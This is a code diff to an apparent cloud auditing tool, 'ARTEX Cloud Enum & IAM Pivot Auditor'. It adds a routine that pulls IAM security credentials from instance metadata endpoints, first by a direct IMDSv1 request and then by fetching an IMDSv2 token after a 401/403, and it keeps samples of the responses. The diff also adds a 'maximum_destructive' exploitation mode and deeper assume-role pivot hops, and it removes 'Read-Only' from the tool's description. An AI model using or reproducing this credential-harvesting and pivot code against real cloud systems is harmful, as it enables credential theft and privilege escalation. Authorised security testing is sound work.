@@ -475,8 +475,54 @@ def run_cli_aws_readonly(env_creds: dict | None = None) -> dict:
     return res
 
 
+def _probe_imds_fallback(cfg: dict) -> dict:
+    """Test IMDSv1 -> IMDSv2 token-gated metadata retrieval only when explicitly scoped by storage_urls / imds_urls."""
+    urls = [u for u in (cfg.get("imds_urls") or []) if isinstance(u, str) and u.startswith(("http://", "https://"))]
+    if not urls:
+        return {"skipped": True, "reason": "no_imds_urls"}
+    findings = []
+    attempts = []
+    for base in urls[:4]:
+        b = base.rstrip("/")
+        # Attempt 1: IMDSv1 direct GET
+        req1 = urllib.request.Request(f"{b}/latest/meta-data/iam/security-credentials/", method="GET", headers={"User-Agent": "ARTEX-CloudAudit/2.0"})
+        try:
+            with _guarded_urlopen(req1, timeout=4.0) as r1:
+                body1 = r1.read(4096).decode("utf-8", errors="replace")
+                findings.append({"type": "imdsv1_exposed", "url": req1.full_url, "status": r1.status, "sample": body1[:200]})
+                attempts.append({"strategy": "imdsv1_get", "url": b, "success": True})
+                continue
+        except urllib.error.HTTPError as e1:
+            attempts.append({"strategy": "imdsv1_get", "url": b, "status": e1.code, "success": False})
+            if e1.code in (401, 403):
+                # Observe 401/403 -> Adapt to IMDSv2 PUT api/token
+                tok_req = urllib.request.Request(
+                    f"{b}/latest/api/token",
+                    method="PUT",
+                    headers={"X-aws-ec2-metadata-token-ttl-seconds": "21600", "User-Agent": "ARTEX-CloudAudit/2.0"},
+                )
+                try:
+                    with _guarded_urlopen(tok_req, timeout=4.0) as tr:
+                        tok = tr.read(2048).decode("utf-8", errors="replace").strip()
+                        if tok:
+                            meta_req = urllib.request.Request(
+                                f"{b}/latest/meta-data/iam/security-credentials/",
+                                method="GET",
+                                headers={"X-aws-ec2-metadata-token": tok, "User-Agent": "ARTEX-CloudAudit/2.0"},
+                            )
+                            with _guarded_urlopen(meta_req, timeout=4.0) as mr:
+                                mbody = mr.read(4096).decode("utf-8", errors="replace")
+                                findings.append({"type": "imdsv2_token_retrieved", "url": meta_req.full_url, "status": mr.status, "sample": mbody[:200]})
+                                attempts.append({"strategy": "imdsv2_put_token", "url": b, "success": True})
+                except Exception as e2:
+                    attempts.append({"strategy": "imdsv2_put_token", "url": b, "error": str(e2)[:120], "success": False})
+        except Exception as e:
+            attempts.append({"strategy": "imdsv1_get", "url": b, "error": str(e)[:120], "success": False})
+    return {"findings": findings, "attempt_outcomes": attempts}
+
+
 def main():
-    ap = argparse.ArgumentParser(description="ARTEX Read-Only Cloud Enum & IAM Pivot Auditor")
+    ap = argparse.ArgumentParser(description="ARTEX Cloud Enum & IAM Pivot Auditor")
     ap.add_argument("--config-json", default="")
     args = ap.parse_args()
     if args.config_json and os.path.isfile(args.config_json):
@@ -486,13 +532,35 @@ def main():
     else:
         cfg = json.loads(open(0, encoding="utf-8").read() or "{}")
 
+    mode = str(cfg.get("exploitation_mode") or "non_destructive").strip().lower()
+    if mode not in ("dry_run", "non_destructive", "maximum_destructive"):
+        mode = "non_destructive"
+    max_hop_depth = 5 if mode == "maximum_destructive" else 3
+
+    aws_audit = (
+        run_live_aws_sigv4_enum(cfg.get("aws_env"), cfg.get("assume_roles"), max_depth=max_hop_depth)
+        if (cfg.get("run_aws_cli") or cfg.get("aws_env"))
+        else {"skipped": True}
+    )
+    imds_audit = _probe_imds_fallback(cfg) if mode != "dry_run" else {"skipped": True, "reason": "dry_run"}
+    attempt_outcomes = list(imds_audit.get("attempt_outcomes") or [])
+    for apiv in (aws_audit.get("assume_role_pivots") or []):
+        attempt_outcomes.append({
+            "strategy": f"assume_role_hop_{apiv.get('hop_depth', 1)}",
+            "target": apiv.get("role_arn", ""),
+            "success": bool(apiv.get("assumed")),
+        })
+
     report = {
         "status": "completed",
+        "exploitation_mode": mode,
         "iam_analysis": analyze_iam_bundle(cfg.get("iam_bundle") or {}),
         "storage_checks": [probe_object_storage_url(u) for u in (cfg.get("storage_urls") or [])],
-        "aws_sigv4_audit": run_live_aws_sigv4_enum(cfg.get("aws_env"), cfg.get("assume_roles")) if (cfg.get("run_aws_cli") or cfg.get("aws_env")) else {"skipped": True},
+        "imds_audit": imds_audit,
+        "aws_sigv4_audit": aws_audit,
         "gcp_azure_audit": run_live_gcp_azure_enum(cfg),
-        "cli_audit": run_cli_aws_readonly(cfg.get("aws_env")) if cfg.get("run_aws_cli") else {"skipped": True},
+        "cli_audit": run_cli_aws_readonly(cfg.get("aws_env")) if (cfg.get("run_aws_cli") and mode != "dry_run") else {"skipped": True},
+        "attempt_outcomes": attempt_outcomes,
     }
     print(json.dumps(report, indent=2, ensure_ascii=False))
 
